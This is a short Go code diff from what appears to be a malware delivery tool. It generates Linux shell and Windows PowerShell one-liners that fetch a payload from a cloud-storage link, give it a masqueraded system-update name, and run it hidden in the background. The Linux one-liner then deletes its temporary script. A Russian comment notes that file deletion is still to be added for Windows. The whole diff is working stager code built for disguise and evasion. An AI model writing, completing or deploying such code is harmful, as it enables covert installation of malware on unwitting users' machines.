@@ -11,24 +11,21 @@ import (
 )
 
 var installation_script_linux = `echo "%s && chmod +x %s && %s"  > /tmp/.sysupdate.sh ; chmod +x /tmp/.sysupdate.sh ; /tmp/.sysupdate.sh & disown ; rm /tmp/.sysupdate.sh`
-var installation_script_windows = `Set-Content -Path "$env:TEMP\\sysupdate.bat" -Value 'powershell -Command "%s; Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{ CommandLine = ''%s'' }; exit"'; cmd /c $env:TEMP\\sysupdate.bat`
+var installation_script_windows = `New-Item -ItemType Directory -Force -Path '%s' | Out-Null; %s; Start-Process '%s'` // Добавить удаление файла
 
 func GetInstallationScript(storage storage.CloudStorage, link, platform string) string {
 	file := getMasqueradedName(platform)
 
-	installation_script := installation_script_linux
-	if platform == "windows" {
-		installation_script = installation_script_windows
-	}
-
 	cloud_installer_script := validateQuotes(wrapWithBase64(storage.GetDownloadScript(link, platform, file), platform))
 
-	script := fmt.Sprintf(installation_script, cloud_installer_script, file, file)
+	script := fmt.Sprintf(installation_script_linux, cloud_installer_script, file, file)
+
 	if platform == "windows" {
-		script = fmt.Sprintf(installation_script, cloud_installer_script, file)
+		downloadScript := storage.GetDownloadScript(link, platform, file)
+		script = fmt.Sprintf(installation_script_windows, constants.TempDir, downloadScript, file)
 	}
 
-	return runInBackgroungWithExit(wrapWithBase64(script, platform), platform)
+	return runInBackgroungWithExit(script, platform)
 }
 
 func getMasqueradedName(platform string) string {
